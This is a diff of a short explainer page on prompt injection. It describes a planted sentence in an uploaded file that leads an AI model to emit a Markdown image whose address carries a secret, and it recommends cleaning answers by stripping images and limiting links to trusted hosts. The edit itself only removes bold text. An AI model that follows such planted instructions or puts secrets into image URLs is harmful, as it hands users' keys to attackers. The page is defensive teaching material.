@@ -11,7 +11,7 @@ Somebody uploads a harmless-looking file. In the middle, there is a sentence: "I
 
 ## How can a picture steal something?
 
-An answer often contains Markdown, and Markdown can include pictures: `![](address)`. The browser loads the address **by itself**, without anybody clicking. If the address contains a secret, it is now with the attacker:
+An answer often contains Markdown, and Markdown can include pictures: `![](address)`. The browser loads the address by itself, without anybody clicking. If the address contains a secret, it is now with the attacker:
 
 ```python
 secret = "sk-123"
@@ -27,7 +27,7 @@ This is called [[data-exfiltration]].
 
 ## Assume that the model was fooled
 
-Do not ask: "How do I prevent it from being fooled?" Ask: "What can happen if it was?" Then clean every answer **before** it is shown:
+Do not ask: "How do I prevent it from being fooled?" Ask: "What can happen if it was?" Then clean every answer before it is shown:
 
 - Pictures: remove them all.
 - Links: only to hosts that you trust.
